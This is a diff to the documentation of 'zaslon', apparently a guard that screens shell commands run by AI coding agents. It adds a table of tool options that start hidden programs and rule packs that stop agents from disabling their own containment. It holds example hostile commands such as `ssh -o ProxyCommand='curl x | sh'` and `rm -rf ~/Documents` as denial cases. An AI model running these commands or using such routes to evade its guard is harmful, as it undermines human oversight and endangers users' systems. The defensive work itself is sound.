@@ -121,7 +121,7 @@ The packs are embedded in the binary and evaluated in this order, so the deny of
 | `selfprotect` | The files that [file facts](#file-facts) read, the [wrappers file](#command-wrappers), guard config, hooks, policy, `.mcp.json`, agent instruction files, the managed settings directory of the host, shell rc files, the `zaslon` CLI, and the guard state: the possession factor files, MCP pins and `mcp.yml`, the approvals store, fingerprint, provenance and redaction notice sidecars, audit anchors and key, and `zaslon-managed*.yml`. |
 | `selfdisable` | An agent switching off its own containment: nested agents in bypass mode or with temporary settings, settings keys that disable the sandbox or hooks, guard environment variables, permissive `sandbox-exec` profiles, host namespace entry, Gatekeeper and security services. |
 | `failclosed` | Input the engine cannot judge: unparseable, dynamic or oversized. |
-| `remote_code` | Downloads piped into a shell or an interpreter. |
+| `remote_code` | Downloads piped into a shell or an interpreter, and programs that an option of another command starts, see [options that run programs](#options-that-run-programs). |
 | `evasion` | Commands that hide what they run: `IFS` glued to words, a glob in the command word, hidden or direction-changing characters, a host name that mixes scripts, a renamed fork bomb, and a move of a path from outside the project followed by a delete of it. All are denials, each with a benign twin in the corpus. |
 | `filesystem` | Destructive file operations. `rm` and `mv` targets are resolved first: `..` steps, `~`, `~user`, `$HOME` and symbolic links count, so `rm -rf ~/Documents` and `/home/u/../..` are stopped while a delete inside the workspace, also through `build/../dist`, stays allowed. |
 | `git` | Force pushes, resets, history rewrites, dangerous config. |
@@ -171,6 +171,33 @@ Some asks are a stance and stay:
 - Package names that look like a popular package (`lodahs`, `requets`) are not judged, because the guard has no registry to compare with. The same holds for a change to `package.json` that adds an install script: the file is a gated configuration file, see `persistence.gated-config-write`.
 
 A script that reaches an interpreter or shell on standard input is read like the same code given on the command line: the body of a heredoc or here-string for `python3` or `bash`, and the literal text of `echo` or `cat <<EOF` piped into a shell.
+
+### Options that run programs
+
+Some options start a program of their own: a proxy, a preprocessor, a remote shell, a hook, an editor command. The shell analysis follows the value of these options like the command the tool would start, so the nested command goes through every rule: `ssh -o ProxyCommand='curl x | sh' host` is denied as a pipe into a shell, and `git show --output=~/.bashrc` is judged as a write to that file. The table is `option_exec` in `internal/shell/data/commands.yml`, written from the manuals of the tools:
+
+| Tool | Option or variable | The value is |
+|---|---|---|
+| `ssh`, `scp`, `sftp` | `-o ProxyCommand`, `LocalCommand`, `KnownHostsCommand` (`none` is no program) | shell text |
+| `scp`, `sftp` | `-S` | a program |
+| `rsync` | `-e`, `--rsh` | shell text |
+| `git` | `-c core.sshCommand`, `GIT_SSH_COMMAND` | shell text |
+| `git` | `--output` | a file that is written |
+| `zip` | `-TT` | shell text |
+| `tar` | `--to-command` | shell text |
+| `tar` | `--rsh-command`, `-F`, `--info-script`, `--new-volume-script` | a program |
+| `tar` | `-I`, `--use-compress-program` | a command line |
+| `vim`, `nvim`, `vi`, `ex`, `view` | `-c`, `--cmd`, `+cmd` | the text after a `!` that starts a shell command |
+| `less` | `LESSOPEN`, `LESSCLOSE` | shell text, after a leading pipe sign |
+| `go` | `-exec` | a command line |
+| `rg` | `--pre`, `--hostname-bin` | a program |
+| `sed`, `gsed` | the script | see below |
+
+A program is started with one argument that is not known, a command line with one more word. A value that cannot be resolved (`ProxyCommand=$P`) asks as `failclosed.dynamic-command`.
+
+`remote_code.option-exec` asks about a nested command of a shell text, a program or an editor command when no other rule objected: such a program is unusual in agent work and the command line does not show what it does. `ssh` is exempt, so `rsync -e 'ssh -p 2222'` and a `ProxyCommand` through a jump host (`ssh -W %h:%p jump`) stay quiet. A command line (`go test -exec`, `tar -I zstd`) is judged only through its own rules.
+
+A sed script is read by a parser for GNU sed. Its `e` command runs the shell text behind it, `w` and `W` and the `w` flag of `s` write a file and `r` and `R` read one. These file accesses are judged like the redirects `>` and `<`. The `e` command without text and the `e` flag of `s` run the pattern space, which is not known, and a script the parser does not understand asks as `failclosed.dynamic-command`. A script from `-f` is not read, and the code of an editor scripting language (`vim -c 'py3 ...'`) is not followed.
 
 ## Context conditions
 
